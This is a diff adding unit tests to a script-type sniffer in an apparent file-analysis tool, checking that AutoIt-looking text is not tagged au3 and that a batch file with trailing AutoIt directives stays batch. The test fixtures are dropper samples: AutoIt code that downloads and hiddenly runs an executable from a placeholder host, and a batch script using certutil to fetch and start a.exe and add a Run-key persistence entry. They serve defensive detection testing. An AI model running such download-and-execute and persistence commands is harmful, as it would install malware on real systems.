@@ -156,3 +156,20 @@ test('script-sniff: ambiguous single-indicator text returns null', () => {
   const text = `Hello world. This is plain English text.\nNo script keywords here, just words.\n`;
   assert.equal(RendererRegistry._sniffScriptKind(ctxFor(text)), null);
 });
+
+// ── AutoIt ──────────────────────────────────────────────────────────────────
+// Text is never tagged `au3` by what it looks like: only a script Loupe took
+// out of a compiled program carries that kind (its member's `scriptKind`).
+// AutoIt-looking lines in a dropper must not choose its language for it.
+
+test('script-sniff: AutoIt source is not tagged au3 by its looks', () => {
+  const text = '#NoTrayIcon\n#include <WinAPI.au3>\nGlobal $sUrl = "http://update.example.invalid/x"\n'
+    + 'Func _Fetch($sTo)\n\tInetGet($sUrl, @TempDir & "\\x.exe")\n\tRun(@TempDir & "\\x.exe", "", @SW_HIDE)\nEndFunc\n';
+  assert.notEqual(RendererRegistry._sniffScriptKind(ctxFor(text)), 'au3');
+});
+
+test('script-sniff: a batch dropper with AutoIt directives after `exit /b` is still batch', () => {
+  const bat = '@echo off\ncertutil -urlcache -split -f http://198.51.100.7/a.exe %TEMP%\\a.exe\nstart "" %TEMP%\\a.exe\n'
+    + 'reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v upd /d %TEMP%\\a.exe /f\nexit /b\n#NoTrayIcon\n#include-once\n';
+  assert.equal(RendererRegistry._sniffScriptKind(ctxFor(bat)), 'bat');
+});
